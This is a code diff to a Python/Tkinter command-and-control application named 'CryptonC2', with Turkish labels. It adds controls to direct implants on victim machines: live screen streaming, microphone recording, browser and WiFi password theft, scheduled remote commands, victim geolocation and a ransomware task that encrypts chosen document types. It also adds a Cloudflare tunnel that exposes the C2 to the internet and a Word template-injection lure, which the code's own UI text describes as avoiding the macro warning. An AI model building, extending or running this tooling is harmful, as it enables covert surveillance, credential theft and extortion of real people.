@@ -180,6 +180,7 @@ class BeaconHandler(http.server.BaseHTTPRequestHandler):
                 fh.write(data)
             APP.log(f"📥 {iid} dosya gonderdi: {safe} ({len(data)} bayt) "
                     f"-> {out}")
+            APP.notify_upload(iid, out)
             self._send_json({"ok": True})
         else:
             self.send_error(404)
@@ -237,6 +238,7 @@ class PayloadHandler(http.server.BaseHTTPRequestHandler):
                 fh.write(data)
             APP.log(f"📥 {iid} dosya gonderdi: {safe} ({len(data)} bayt) "
                     f"-> {out}")
+            APP.notify_upload(iid, out)
             self.send_response(200)
             self.end_headers()
         else:
@@ -289,7 +291,15 @@ class CryptonC2App:
         self.lock = threading.Lock()
         self.servers = []
         self.running = False
-        self.tunnel = None        # ngrok (host, port)
+        self.tunnel = None        # ngrok / cloudflare (host, port)
+        self.geo = {}             # iid -> (lat, lon, "sehir, ulke")
+        self.ransom_keys = {}     # iid -> anahtar (hex)
+        self.live_on = False
+        self.live_win = None
+        self.live_iid = None
+        self.live_lbl = None
+        self.live_photo = None
+        self.jobs = []            # zamanlanmis gorevler
         self.vt_cancel = threading.Event()
 
         self.setup_ui()
@@ -406,8 +416,11 @@ class CryptonC2App:
                                         style="Crypton.TButton",
                                         command=self.toggle_server)
         self.start_srv_btn.pack(side="left", padx=(0, 10))
-        ttk.Button(srv, text="🌍 ngrok Tüneli", style="Ghost.TButton",
-                   command=self.start_ngrok).pack(side="left", padx=(0, 10))
+        ttk.Button(srv, text="🌍 ngrok", style="Ghost.TButton",
+                   command=self.start_ngrok).pack(side="left", padx=(0, 6))
+        ttk.Button(srv, text="☁ Cloudflare", style="Ghost.TButton",
+                   command=self.start_cloudflare).pack(side="left",
+                                                        padx=(0, 10))
         ttk.Label(srv, text="C2 IP:", style="Panel.TLabel"
                   ).pack(side="left", padx=(0, 4))
         self.c2_ip = tk.StringVar(value=get_local_ip())
@@ -444,25 +457,41 @@ class CryptonC2App:
                    command=self.send_exec).pack(side="left", padx=(0, 8))
 
         quick = tk.Frame(f, bg=self.C_PANEL)
-        quick.pack(fill="x", padx=12, pady=(0, 6))
+        quick.pack(fill="x", padx=12, pady=(0, 4))
         for text, style, cmd in (
                 ("📸 Ekran Görüntüsü", "Blue.TButton", self.send_screenshot),
+                ("🎥 Canlı Ekran", "Blue.TButton", self.toggle_live),
                 ("📂 Klasör Listele", "Ghost.TButton", self.ask_ls),
                 ("⚙ Süreçler", "Ghost.TButton",
                  lambda: self.send_simple("tasklist", "")),
-                ("🌐 Ağ Bağlantıları", "Ghost.TButton",
-                 lambda: self.send_simple("netstat", "")),
+                ("🌐 Ağ", "Ghost.TButton",
+                 lambda: self.send_simple("netstat", ""))):
+            ttk.Button(quick, text=text, style=style, command=cmd
+                       ).pack(side="left", padx=(0, 6))
+        quick2 = tk.Frame(f, bg=self.C_PANEL)
+        quick2.pack(fill="x", padx=12, pady=(0, 6))
+        for text, style, cmd in (
                 ("🔑 WiFi Şifreleri", "Ghost.TButton",
                  lambda: self.send_simple("wifi", "")),
+                ("🔐 Tarayıcı Şifreleri", "Ghost.TButton",
+                 lambda: self.send_simple("browsers", "")),
                 ("📋 Pano", "Ghost.TButton",
                  lambda: self.send_simple("clip", "")),
+                ("🎤 Mikrofon", "Ghost.TButton", self.ask_mic),
+                ("📡 USB Alarmı", "Ghost.TButton",
+                 lambda: self.send_simple("usb", "on")),
+                ("💰 Ransom (seçili klasör)", "Ghost.TButton",
+                 self.ask_ransom),
+                ("🔓 Deşifre Et", "Ghost.TButton", self.ask_decrypt),
+                ("🗺 Harita", "Ghost.TButton", self.open_map),
+                ("⏰ Görev Planla", "Ghost.TButton", self.plan_job),
                 ("⌨ Keylogger ON", "Ghost.TButton",
                  lambda: self.send_simple("keylog", "on")),
-                ("⌨ Keylogger OFF", "Ghost.TButton",
+                ("⌨ OFF", "Ghost.TButton",
                  lambda: self.send_simple("keylog", "off")),
                 ("🔒 Persist", "Ghost.TButton",
                  lambda: self.send_simple("persist", "")),
-                ("⏹ Implantı Kapat", "Danger.TButton",
+                ("⏹ Kapat", "Danger.TButton",
                  lambda: self.send_simple("die", ""))):
             ttk.Button(quick, text=text, style=style, command=cmd
                        ).pack(side="left", padx=(0, 6))
@@ -541,6 +570,22 @@ class CryptonC2App:
                   style="Panel.TLabel").pack(side="left", padx=(10, 4))
         self.doc_name = ttk.Entry(row1, width=28)
         self.doc_name.pack(side="left")
+
+        row1b = tk.Frame(box, bg=self.C_PANEL)
+        row1b.pack(fill="x", padx=12, pady=(0, 6))
+        ttk.Label(row1b, text="Dağıtım yöntemi:", style="Panel.TLabel"
+                  ).pack(side="left", padx=(0, 6))
+        self.doc_method = tk.StringVar(value="macro")
+        ttk.Radiobutton(row1b, text="Makro dokümanı (kullanıcı 'Etkinleştir'"
+                                    " der)",
+                        variable=self.doc_method,
+                        value="macro").pack(side="left", padx=(0, 14))
+        ttk.Radiobutton(row1b, text="⚡ Şablon enjeksiyonu (.docx — makro "
+                                    "uyarısı YOK!)",
+                        variable=self.doc_method,
+                        value="template").pack(side="left")
+        ttk.Label(row1b, text="(sadece Word)", style="Dim.TLabel"
+                  ).pack(side="left", padx=(8, 0))
 
         row2 = tk.Frame(box, bg=self.C_PANEL)
         row2.pack(fill="x", padx=12, pady=(4, 6))
@@ -674,6 +719,242 @@ class CryptonC2App:
         self.log("⏹ Sunucu durduruldu. (Implantlar tekrar bağlanmayı "
                  "deneyecek)")
 
+    # ---------- yeni ozellik metodlari (v1.2) ----------
+    def ask_mic(self):
+        sec = tk.simpledialog.askstring(
+            "Mikrofon Kaydı", "Kaç saniye kayıt alınsın?",
+            initialvalue="5", parent=self.root)
+        if sec:
+            try:
+                sec = int(sec)
+            except ValueError:
+                sec = 5
+            if self._queue_task({"cmd": "mic", "arg": str(sec)}):
+                self.log(f"🎤 mikrofon kaydi istegi ({sec} sn) — "
+                         f"received/ klasorune mic.wav dusecek")
+
+    def ask_ransom(self):
+        folder = tk.simpledialog.askstring(
+            "Ransom Simülatörü", "Hedefte şifrelenecek klasör:",
+            initialvalue=self.file_path_var.get() or "C:\\Users\\",
+            parent=self.root)
+        if not folder:
+            return
+        exts = tk.simpledialog.askstring(
+            "Uzantılar", "Şifrelenecek uzantılar (virgülle):",
+            initialvalue=".docx,.xlsx,.pdf,.jpg,.txt,.pptx",
+            parent=self.root)
+        if exts is None:
+            return
+        if self._queue_task({"cmd": "ransom",
+                             "arg": f"{folder.strip()}|{exts.strip()}"}):
+            self.log(f"💰 ransom görevi kuyruğa alındı: {folder} "
+                     f"({exts}) — anahtar sonuçta dönecek")
+
+    def ask_decrypt(self):
+        folder = tk.simpledialog.askstring(
+            "Deşifre Et", "Hedefteki klasör:",
+            initialvalue=self.file_path_var.get() or "C:\\Users\\",
+            parent=self.root)
+        if not folder:
+            return
+        keys = list(self.ransom_keys.values())
+        key = tk.simpledialog.askstring(
+            "Anahtar", "Şifreleme anahtarı (hex):",
+            initialvalue=(keys[-1] if keys else ""), parent=self.root)
+        if not key:
+            return
+        if self._queue_task({"cmd": "decrypt",
+                             "arg": f"{folder.strip()}|{key.strip()}"}):
+            self.log("🔓 deşifre görevi kuyruğa alındı")
+
+    def toggle_live(self):
+        """Canlı ekran: 2.5 sn'de bir ekran görüntüsü ister, pencerede gösterir."""
+        iid = self._selected_implant()
+        if not iid:
+            messagebox.showinfo("Bilgi", "Önce bir implant seç.")
+            return
+        if self.live_on:
+            self.live_on = False
+            self.log("🎥 Canlı ekran durduruldu.")
+            return
+        self.live_on = True
+        self.live_iid = iid
+        self.log(f"🎥 Canlı ekran PAYLAŞIMI başladı: {iid} "
+                 f"(2.5 sn aralık) — tekrar basınca durur.")
+        self._open_live_window()
+        threading.Thread(target=self._live_loop, daemon=True).start()
+
+    def _live_loop(self):
+        while self.live_on:
+            try:
+                with self.lock:
+                    self.tasks.setdefault(self.live_iid, []).append(
+                        {"cmd": "screenshot", "arg": ""})
+            except Exception:
+                pass
+            time.sleep(2.5)
+
+    def _open_live_window(self):
+        if self.live_win is not None:
+            try:
+                self.live_win.destroy()
+            except Exception:
+                pass
+        win = tk.Toplevel(self.root)
+        win.title("🎥 Canlı Ekran — CryptonC2")
+        win.configure(bg=self.C_BG)
+        win.geometry("960x560")
+        lbl = ttk.Label(win, text="ilk kare bekleniyor...",
+                        style="TLabel", anchor="center")
+        lbl.pack(fill="both", expand=True)
+        self.live_win = win
+        self.live_lbl = lbl
+        self.live_photo = None
+        win.protocol("WM_DELETE_WINDOW", lambda: setattr(self, "live_on",
+                                                         False))
+        win.bind("<Destroy>", lambda e: setattr(self, "live_on", False))
+
+    def notify_upload(self, iid, path):
+        """Sunucuya dosya geldiginde (ekran goruntusu vb.) cagrilir."""
+        self.log(f"📥 {iid} → {os.path.basename(path)} "
+                 f"({os.path.getsize(path)} bayt)")
+        if self.live_on and iid == self.live_iid and path.lower() \
+                .endswith(".png"):
+            self.root.after(0, lambda p=path: self._show_live(p))
+
+    def _show_live(self, path):
+        try:
+            if self.live_win is None:
+                return
+            img = tk.PhotoImage(file=path)
+            w = max(1, img.width() // 960 + (1 if img.width() % 960 else 0))
+            self.live_photo = img.subsample(w, w) if w > 1 else img
+            if self.live_lbl.winfo_exists():
+                self.live_lbl.configure(image=self.live_photo, text="")
+        except Exception as e:
+            self.log(f"⚠ canlı ekran hatasi: {e}")
+
+    def plan_job(self):
+        """Zamanlanmis gorev: X saniyede bir ayni komutu tekrarlar."""
+        cmd = tk.simpledialog.askstring(
+            "Görev Planla", "Komut (örn: screenshot, dir, "
+                            "ls C:\\Users):", parent=self.root)
+        if not cmd:
+            return
+        sec = tk.simpledialog.askstring(
+            "Aralık", "Kaç saniyede bir çalışsın?", initialvalue="60",
+            parent=self.root)
+        if not sec:
+            return
+        try:
+            sec = max(5, int(sec))
+        except ValueError:
+            sec = 60
+        iid = self._selected_implant()
+        if not iid:
+            return
+        c = cmd.strip()
+        if c.lower().startswith("ps> "):
+            task = {"cmd": "ps", "arg": c[4:]}
+        elif c.lower().startswith("ls "):
+            task = {"cmd": "ls", "arg": c[3:]}
+        else:
+            task = {"cmd": "exec", "arg": c}
+        self.jobs.append([iid, sec, task, time.time() + sec])
+        self.log(f"⏰ ZAMANLANMIŞ GÖREV: {iid} her {sec} sn → "
+                 f"'{c}'")
+
+    def _job_ticker(self):
+        while True:
+            time.sleep(1)
+            now = time.time()
+            for job in self.jobs:
+                iid, sec, task, nxt = job
+                if now >= nxt:
+                    with self.lock:
+                        self.tasks.setdefault(iid, []).append(dict(task))
+                    job[3] = now + sec
+
+    def start_cloudflare(self):
+        """cloudflared quick tunnel (hesap/Token gerektirmez)."""
+        cf = shutil.which("cloudflared")
+        if not cf:
+            messagebox.showinfo(
+                "cloudflared yok",
+                "cloudflared kurulu degil.\n\nKali: sudo apt install "
+                "cloudflared\nveya: https://github.com/cloudflare/cloudflared/"
+                "releases\n\nTekrar '☁ Cloudflare'e bas.")
+            return
+        def _run():
+            try:
+                p = subprocess.Popen(
+                    ["cloudflared", "tunnel", "--no-autoupdate", "--url",
+                     f"https://127.0.0.1:{HTTPS_PORT}"],
+                    stdout=subprocess.PIPE, stderr=subprocess.STDOUT,
+                    text=True, encoding="utf-8", errors="replace",
+                    bufsize=1)
+                self.log("☁ cloudflared baslatildi, tuzel adresi bekleniyor...")
+                deadline = time.time() + 30
+                while time.time() < deadline:
+                    line = p.stdout.readline()
+                    if not line:
+                        if p.poll() is not None:
+                            break
+                        continue
+                    m = re.search(r"https://[a-z0-9-]+\.trycloudflare\.com",
+                                  line)
+                    if m:
+                        url = m.group(0)
+                        host = url.split("://", 1)[1]
+                        self.tunnel = (host, 443)
+                        self.root.after(0, lambda h=host:
+                                        self.payload_url.set(f"{h}:443"))
+                        self.log(f"☁ CLOUDFLARE TUNEL AKTIF: {url}")
+                        self.log("ℹ Payload Üretici artık bu adresi kullanır "
+                                 "(internetten erişim).")
+                        break
+                else:
+                    self.log("⚠ cloudflared adresi okunamadi.")
+                p.wait()
+            except Exception as e:
+                self.log(f"❌ cloudflare hata: {e}")
+        threading.Thread(target=_run, daemon=True).start()
+
+    def open_map(self):
+        """Implantin public IP'sinden konum (ip-api) -> harita."""
+        iid = self._selected_implant()
+        if not iid:
+            messagebox.showinfo("Bilgi", "Önce bir implant seç.")
+            return
+        g = self.geo.get(iid)
+        if not g:
+            messagebox.showinfo("Bilgi", "Bu implant icin konum henuz yok — "
+                                         "public IP alinamamis olabilir.")
+            return
+        import webbrowser
+        webbrowser.open(f"https://www.google.com/maps?q={g[0]},{g[1]}")
+        self.log(f"🗺 Harita acildi: {g[2]} ({g[0]}, {g[1]})")
+
+    def _geo_lookup(self, iid):
+        info = self.implants.get(iid, {}).get("info", {})
+        ip = info.get("public_ip") or ""
+        if not ip:
+            return
+        try:
+            with urllib.request.urlopen(
+                    f"http://ip-api.com/json/{ip}?fields=status,city,country,"
+                    f"lat,lon", timeout=6) as r:
+                d = json.loads(r.read().decode())
+            if d.get("status") == "success":
+                self.geo[iid] = (d.get("lat"), d.get("lon"),
+                                 f"{d.get('city')}, {d.get('country')}")
+                self.log(f"🗺 {iid} konum: {d.get('city')}, "
+                         f"{d.get('country')} ({d.get('lat')}, {d.get('lon')})"
+                         f" — 'Harita' ile ac")
+        except Exception:
+            pass
+
     # ---------- beacon isleme (server thread'den cagrilir) ----------
     def handle_beacon(self, data, ip):
         iid = str(data.get("id", "?"))[:16]
@@ -702,6 +983,8 @@ class CryptonC2App:
         self.log(f"👤 YENİ İMPLANT BAĞLANDI: {iid} — {info.get('user')}@"
                  f"{info.get('host')} ({info.get('ip')}) "
                  f"[{info.get('os', '?')}]")
+        threading.Thread(target=self._geo_lookup, args=(iid,),
+                         daemon=True).start()
 
     def _handle_result(self, iid, r):
         rtype = r.get("type")
@@ -730,6 +1013,16 @@ class CryptonC2App:
             def _app():
                 self._update_file_tree(iid, r)
             self.root.after(0, _app)
+        elif rtype == "ransom":
+            data = r.get("data", "")
+            key = ""
+            if "anahtar=" in data:
+                key = data.split("anahtar=")[-1].strip()
+                self.ransom_keys[iid] = key
+            self.log(f"💰 {iid} RANSOM: {data} — anahtar kaydedildi "
+                     f"(🔓 Deşifre Et için hazır)")
+        elif rtype == "usb":
+            self.log(f"📡 {iid} {r.get('data', '')}")
         else:
             self.log(f"ℹ {iid}: {r.get('data', '')}")
 
@@ -933,11 +1226,20 @@ class CryptonC2App:
         kind = self.doc_kind.get()
         name = self.doc_name.get().strip() or None
         try:
-            path = docgen.make_payload(kind, c2, filename=name)
-            self.log(f"🔨 Dokuman uretildi: {path}  (C2: {c2})")
-            self.log("ℹ Dosyayi hedef makineye gonder, acilmasinda "
-                     "makrolari etkinlestirmesini bekle — implant "
-                     "burada belirecek.")
+            if self.doc_method.get() == "template" and kind == "word":
+                # 1) makro sablonunu dosya servisine koy (Word ceker)
+                os.makedirs(FILES_DIR, exist_ok=True)
+                docgen.make_payload("word", c2, out_dir=FILES_DIR,
+                                    filename="pt.dotm")
+                # 2) makrosuz .docx uret (uyari banneri yok)
+                path = docgen.make_docx_template_injection(
+                    c2, out_dir="payloads", filename=name)
+                self.log(f"⚡ ŞABLON ENJEKSİYONU: {path}")
+                self.log(f"ℹ Makro şablonu hazır: {FILES_DIR}\\pt.dotm "
+                         f"(Word belgeyi açınca sunucudan çeker)")
+            else:
+                path = docgen.make_payload(kind, c2, filename=name)
+                self.log(f"🔨 Dokuman uretildi: {path}  (C2: {c2})")
             self.last_payload = path
             messagebox.showinfo("Dokuman Üretildi",
                                 f"Dosya: {path}\nC2: {c2}")
@@ -1042,6 +1344,7 @@ def main():
             except Exception:
                 break
     threading.Thread(target=_ticker, daemon=True).start()
+    threading.Thread(target=APP._job_ticker, daemon=True).start()
 
     root.mainloop()
 
